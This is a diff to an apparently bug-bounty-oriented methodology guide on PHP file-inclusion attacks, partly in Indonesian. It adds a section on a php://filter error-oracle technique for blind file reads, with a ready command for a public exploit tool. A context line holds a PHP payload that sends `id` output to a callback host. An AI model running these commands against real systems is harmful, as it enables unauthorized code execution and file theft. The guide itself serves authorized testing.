@@ -119,6 +119,23 @@ Notes / gotchas:
 - For blind targets, set the chain payload to a Collaborator callback (`<?php file_get_contents("http://x.<collab>/".`id`);?>`) to confirm execution OOB.
 - This works even when log poisoning fails (unreadable logs, `open_basedir`). Try it whenever you have a php:// filter read.
 
+### Phase 4b — Filter-Chain Error Oracle (blind file read, no output)
+Sink yang **tidak include** dan **tidak menampilkan isi** file tetap bisa membaca file bila
+menerima `php://filter`: `sha1_file`, `md5_file`, `hash_file`, `file_exists`, `filesize`,
+`getimagesize`, `file_get_contents` yang hasilnya dibuang, `copy`. Rantai `iconv` membuat
+memori meledak/error hanya bila karakter tertentu muncul → oracle per karakter.
+
+```bash
+# synacktiv/php_filters_chain_oracle_exploit
+python3 filters_chain_oracle_exploit.py --target 'https://$TARGET/check_integrity.php' \
+  --file /etc/hostname --parameter file_name \
+  --headers '{"Cookie":"PHPSESSID=<own>"}' --data '{"user_hash":"dummy"}'
+```
+- Sinyal: param path/nama file di fitur "verify/checksum/integrity/thumbnail/size".
+- Bukti: baca file tak sensitif (`/etc/hostname`, file app publik) beberapa byte; jangan
+  tarik secret/config. Ratusan request per byte → minta izin bila program membatasi rate,
+  dan pakai `--time_based_attack`/delay bila perlu.
+
 ### Phase 5 — Code-Execution Wrappers (config prerequisites)
 ```bash
 # data:// — executes inline; REQUIRES allow_url_include=On
